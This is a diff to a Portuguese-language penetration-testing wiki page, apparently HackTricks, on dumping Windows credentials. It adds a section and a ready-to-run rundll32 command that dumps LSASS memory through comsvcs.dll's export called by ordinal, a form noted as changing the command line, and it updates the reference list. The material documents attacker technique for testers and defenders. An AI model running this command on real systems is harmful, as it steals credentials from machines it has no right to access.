@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Você pode automatizar esse processo com** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Invocação baseada em ordinal:** `rundll32.exe` pode invocar a mesma exportação de `comsvcs.dll` como `#+000024`, em vez de nomear `MiniDump`. No caso relatado, `tasklist` e `find` identificaram o PID do LSASS. Isso altera a linha de comando, não o acesso necessário para fazer o dump do LSASS. O arquivo de saída não precisa ter a extensão `.dmp`.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Despejando o lsass com o Gerenciador de Tarefas**
 
 1. Clique com o botão direito na barra de tarefas e clique em Gerenciador de Tarefas
@@ -559,9 +565,6 @@ Isso significa que **a vinculação ao hardware impede a exportação para fora 
 - Gere um alerta para **despejos de memória do Chrome** ou acessos suspeitos à memória entre processos.
 - Investigue solicitações repetidas de **PIN de recuperação do Gerenciador de senhas do Google** ou novas integrações inesperadas.
 - Lembre-se de que o **`signCount`** do WebAuthn geralmente não é útil para chaves de acesso sincronizadas, pois pode permanecer constante; portanto, a detecção clássica de clonagem é ineficaz.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
 - [1] [Unit 42 – Uma investigação sobre anos de operações não detectadas que visavam setores de alto valor](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ Isso significa que **a vinculação ao hardware impede a exportação para fora 
 - [15] [Microsoft Learn: Proteção e gerenciamento de credenciais](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - entradas compatíveis e guia de início rápido](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: Ponto de controle](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf - HTB: Checkpoint](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUIC e Covert: RATs inovadores baseados em HTTP/3 têm como alvo governos do Sudeste Asiático](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
